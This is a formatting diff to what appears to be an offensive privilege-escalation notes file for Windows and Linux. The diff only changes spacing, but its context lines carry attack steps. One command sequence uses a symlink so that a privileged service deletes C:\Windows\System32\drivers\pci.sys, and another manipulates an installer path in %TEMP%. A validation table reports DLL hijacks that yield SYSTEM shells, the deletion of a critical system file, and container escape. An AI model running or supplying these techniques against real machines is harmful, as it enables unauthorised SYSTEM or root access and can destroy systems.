@@ -48,6 +48,7 @@ Tools:
 - `mklink /J` — built-in, no special privs for directory junctions
 
 **Variant A: Rename bypass:**
+
 ```cmd
 rename "%userprofile%\Desktop\protected_folder" protected_folder_moved
 CreateSymlink.exe "%userprofile%\Desktop\protected_folder\protected.dat" C:\Windows\System32\drivers\pci.sys
@@ -55,6 +56,7 @@ REM Trigger service delete op → SYSTEM deletes pci.sys
 ```
 
 **Variant B: Update log path:**
+
 ```cmd
 rmdir /S /Q "%temp%\TargetApp\Installer"
 mkdir "%temp%\TargetApp"
@@ -124,7 +126,7 @@ Prereq: container has `x11` plug connected, terminal open on same display.
 ## Validation
 
 | Technique | Validation | Expected |
-| ---|---|---|
+| --- | --- | --- |
 | DLL hijack (user PATH) | `whoami` in spawned shell | `NT AUTHORITY\SYSTEM` after schtasks |
 | DLL hijack (MSI repair) | `whoami` in spawned shell | `NT AUTHORITY\SYSTEM` directly |
 | Symlink deletion | Verify target file removed | Critical system file deleted |
@@ -138,7 +140,7 @@ Prereq: container has `x11` plug connected, terminal open on same display.
 ## Key Takeaways
 
 | Pattern | Windows | Linux |
-|---|---|---|
+| --- | --- | --- |
 | Root cause | Privileged proc on user-controlled path | Kernel/linker trusts user-controlled input |
 | Input | PATH dirs, %TEMP%, filesystem paths | LD_LIBRARY_PATH, CWD, BPF programs |
 | Primitive | Arb file write/delete, SYSTEM exec | Root exec, container escape |
